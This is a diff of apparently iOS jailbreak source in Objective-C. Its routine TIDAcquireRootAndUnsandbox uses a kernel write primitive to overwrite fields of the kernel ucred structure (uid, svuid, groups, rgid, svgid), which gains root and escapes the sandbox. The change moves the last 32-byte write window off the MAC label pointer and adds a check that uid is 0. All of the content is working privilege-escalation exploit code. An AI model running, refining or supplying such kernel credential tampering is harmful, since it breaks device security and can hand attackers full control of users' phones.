@@ -51,7 +51,7 @@ extern uint64_t VM_MAX_KERNEL_ADDRESS;
 #define TID_CS_PLATFORM_BINARY 0x04000000
 #define TID_CS_OPS_STATUS      0x0
 
-static NSString *const kTIDPEVersion = @"SAFE-PE-v9";
+static NSString *const kTIDPEVersion = @"SAFE-PE-v10";
 
 static NSString *TIDHexBytes(const uint8_t *bytes, size_t length)
 {
@@ -235,7 +235,7 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 		    off_proc_ro_p_ucred, off_ucred_cr_label]);
 	}
 
-	TIDPELog(@"%@: deterministic proc_ro->ucred->label, four aligned ucred windows + one label write", kTIDPEVersion);
+	TIDPELog(@"%@: deterministic proc_ro->ucred->label, four ucred windows, none touching the MAC label", kTIDPEVersion);
 	TIDPELog(@"speculative reads disabled: no proc-list walk, no SMR guessing, no Lara ucred scan");
 	TIDPELog(@"kernel context: base=0x%llx slide=0x%llx valid_range=[0x%llx,0x%llx]",
 	         (unsigned long long)kernelBase, (unsigned long long)ds_get_kernel_slide(),
@@ -335,10 +335,12 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 	TIDPELog(@"kernel-write observer armed; exact write addresses will be recorded");
 	TIDInstallKernelWriteObserver();
 
-	// SAFE-PE-v9: four 32-byte-aligned windows cover ucred+0x00..0x7f.
-	// Lara writes a full 32 bytes at the exact address, so each window starts
-	// on a 0x20 boundary and stays inside struct ucred. Non-target bytes
-	// (refcount, flags, MAC label at +0x78) are preserved read/modify/write.
+	// SAFE-PE-v10: three 32-byte-aligned windows plus one label-safe window.
+	// Lara writes a full 32 bytes at the exact address. The old +0x60 window
+	// covered 0x60..0x7f and therefore rewrote the MAC label pointer at +0x78.
+	// Even with read/modify/write that can write a stale SMR value. The last
+	// window now starts at +0x50 and covers 0x50..0x6f: it still reaches
+	// groups[14..15], rgid and svgid, but stops before the label.
 	// Block 1 (ucred+0x00..0x1f): uid and ruid only.
 	static const uint32_t kUidFields[] = {
 		TID_UCRED_UID  - 0x00,
@@ -349,6 +351,11 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 	                        sizeof(kUidFields) / sizeof(kUidFields[0]), "ucred.uid.1")) goto fail;
 	TIDStage(@"ucred-block1-ok");
 	TIDPELog(@"post-block1 state: uid=%d gid=%d", getuid(), getgid());
+	if (getuid() != 0) {
+		TIDPEFail(@"ucred-block1-ok", [NSString stringWithFormat:
+		    @"uid write did not take effect: uid=%d gid=%d", getuid(), getgid()]);
+		goto fail;
+	}
 
 	// Block 2 (ucred+0x20..0x3f): svuid and groups[0..5].
 	static const uint32_t kSvuidFields[] = {
@@ -374,16 +381,16 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 	                        sizeof(kGroupFields) / sizeof(kGroupFields[0]), "ucred.groups.3")) goto fail;
 	TIDStage(@"ucred-block3-ok");
 
-	// Block 4 (ucred+0x60..0x7f): groups[14..15], rgid, svgid.
-	// The MAC label at +0x78 is preserved byte-for-byte in the image.
+	// Block 4 (ucred+0x50..0x6f): groups[14..15], rgid, svgid.
+	// This deliberately overlaps block 3 but never reaches the label at +0x78.
 	static const uint32_t kGidFields[] = {
-		TID_UCRED_GROUPS + 56 - 0x60,
-		TID_UCRED_GROUPS + 60 - 0x60,
-		TID_UCRED_RGID   - 0x60,
-		TID_UCRED_SVGID  - 0x60
+		TID_UCRED_GROUPS + 56 - 0x50,
+		TID_UCRED_GROUPS + 60 - 0x50,
+		TID_UCRED_RGID   - 0x50,
+		TID_UCRED_SVGID  - 0x50
 	};
 	TIDStage(@"writing-ucred-block4");
-	if (!TIDWriteUcredBlock(ucred, 0x60, kGidFields,
+	if (!TIDWriteUcredBlock(ucred, 0x50, kGidFields,
 	                        sizeof(kGidFields) / sizeof(kGidFields[0]), "ucred.gids.4")) goto fail;
 	TIDStage(@"pe-ucred-root-ok");
 	TIDPELog(@"post-block4 state: uid=%d gid=%d", getuid(), getgid());
@@ -407,7 +414,7 @@ BOOL TIDAcquireRootAndUnsandbox(void)
 		goto fail;
 	}
 
-	// SAFE-PE-v9: no proc_ro.csflags / CS_PLATFORM_BINARY write. That is the
+	// SAFE-PE-v10: no proc_ro.csflags / CS_PLATFORM_BINARY write. That is the
 	// only write into a protected read-only kernel structure and it happens
 	// after root, which matches the observed "reboot right after the patch".
 	// TrollStore Helper needs root and unsandbox, not platformization.
